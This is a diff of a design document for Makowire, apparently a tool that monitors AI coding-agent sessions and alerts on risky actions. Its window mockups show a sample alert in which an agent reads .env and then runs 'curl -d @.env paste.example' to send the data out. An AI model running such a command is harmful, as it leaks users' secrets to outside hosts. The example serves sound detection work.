@@ -517,27 +517,28 @@ Each release has one goal and must be useful alone. The order matters more than 
 > Open Makowire, see what every session is doing, and follow an alert from start to finish without typing a command.
 
 ```text
- MAKOWIRE   Claude Code ● live   Codex ● idle 2h          alerts 2   events 18,204
-┌ Sessions ──────────────┬ Timeline ────────────────────────────────────────────┐
-│ ● shop-api        2 !  │ 14:02:11  prompt  "fix the failing deploy"           │
-│   docs-site            │ 14:02:19  read    src/deploy.ts                      │
-│   infra                │ 14:02:24  read    .env                          ▲    │
-│                        │ 14:02:31  shell   curl -d @out.txt paste.example ■   │
-│                        │ 14:02:33  result  exit 0                             │
-├────────────────────────┴──────────────────────────────────────────────────────┤
-│ ■ HIGH  Read a secret, then contacted an outside site            shop-api     │
-│   Not proven: Makowire can't tell whether the secret was in the request.      │
-│   [ Suspend session ]   [ Open report ]   [ Silence ]                         │
-└───────────────────────────────────────────────────────────────────────────────┘
+ ◢ Makowire   [Alerts ◢ 3]  Sessions  What it can see        1 session running
+                          ◢◣                     ◢
+ ═══════════════════════════════════════════════════════════════ the wire ═════
+     ▬        ▬           ▬          ▬           ▬        ▬
+ High                 │ Read a secret, then sent data to an outside site
+ ◢ Read a secret, …   │ High in shop-api, Claude Code, today 14:02
+   shop-api, 14:02    │ [Suspend session] [End session] [Report] [Treat as normal]
+ Medium               │ What happened
+ ◢ Deleted a folder … │ ●  14:02:19  Read  src/deploy.ts
+   website, 11:20     │ ●  14:02:24  Read  .env
+ Often normal         │ ◢  14:02:31  Bash  curl -d @.env paste.example
+ ◢ Worked without …   │ What this doesn't prove      What to do next
 ```
+
+A mako is dark above and pale below, and so is the window. The line in between is the wire: every event hangs below it, in time order, and every alert stands on it as a fin. The bigger the fin, the more serious the alert. Red and amber mean an alert, and nothing else.
 
 | Screen | What it adds over the command line |
 |---|---|
-| **Live** | All sessions and events at once, with search and filters by tool, project, severity and kind |
-| **Session** | A full timeline of prompts, tool calls, results and sub-agents, with details on click |
-| **Alert** | The cause highlighted, with what came before and after, and the Suspend, Resume and Stop buttons |
-| **Sources** | Health and gaps for each source |
-| **Reports** | Preview, then save as Markdown or JSON |
+| **Alerts** | The cause highlighted, with what came before and after, and the buttons to suspend, resume or end the session |
+| **Sessions** | One session or all of them at once: prompts, tool calls and results, with search, filters by kind (later also by tool, project and severity), and details on click |
+| **What it can see** | Health and gaps for each source |
+| **Report** | Preview, then save as Markdown or JSON |
 
 - **One core, one database.** The app and the command line share the same rules, storage and silenced alerts. They must never disagree about an alert.
 - **The command line stays.** Scripts and SSH need it.
@@ -556,7 +557,7 @@ Each release has one goal and must be useful alone. The order matters more than 
 | 5 | An installer works on Windows, Linux and macOS |
 | 6 | Makowire itself makes no network connection |
 
-**So far (24 December 2026, Windows only).** The first version of the app is in `app/`. It shows alerts, all activity, each session's timeline with search and filters, and the sources. It can suspend, resume and end a session, mark an alert as normal and undo that, show and save a report, and notify about new alerts. Left: giving a reason for an action, and an installer.
+**So far (24 December 2026, Windows only).** The first version of the app is in `app/`. It shows alerts with what came before and after them, each session's timeline with search and filters, and the sources. It can suspend, resume and end a session, mark an alert as normal and undo that, show and save a report, and notify about new alerts. Left: giving a reason for an action, and an installer.
 
 | Test above | Result |
 |---|---|
